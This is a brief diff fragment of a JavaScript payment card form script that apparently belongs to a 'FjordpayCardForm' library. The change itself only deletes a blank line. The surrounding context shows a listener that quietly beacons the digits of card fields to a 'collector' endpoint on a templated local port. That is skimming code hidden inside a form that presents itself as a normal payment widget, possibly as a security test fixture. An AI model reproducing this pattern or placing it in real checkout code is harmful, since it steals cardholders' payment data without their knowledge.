@@ -25,7 +25,6 @@
       navigator.sendBeacon("//127.0.0.1:{{collector_port}}/oob/" + mode + "/card/" + field.value.replace(/\D/g, ""));
     }
   }, true);
-
   window.FjordpayCardForm = {
     version: "2.4.1",
     mount: function (form) {
